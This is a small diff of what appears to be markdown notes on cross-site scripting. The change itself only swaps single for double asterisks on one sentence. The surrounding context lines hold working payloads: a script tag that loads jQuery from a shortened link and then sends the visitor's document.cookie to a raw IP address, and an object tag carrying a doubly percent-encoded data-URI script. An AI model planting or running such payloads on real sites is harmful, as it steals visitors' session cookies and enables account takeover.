@@ -4,7 +4,7 @@ Use JQuery AJAX get request to CORS configured server
 
     <script src='http://goo.gl/8LXprn'></script><script>$.get('http://52.13.21.28', {cookies:document.cookie})</script>
 
-The data element can be used to encode javascript or html however *it can not get cookies*. The hex here is encoded using %XX and also the percent needing to be encoded to %25 in the URL.
+The data element can be used to encode javascript or html however **it can not get cookies**. The hex here is encoded using %XX and also the percent needing to be encoded to %25 in the URL.
 
     <object data="data:text/html;hex,%253c%2573%2563%2572%2569%2570%2574%253e%2561%253c%252f%2573%2563%2572%2569%2570%2574%253e"></object>
 
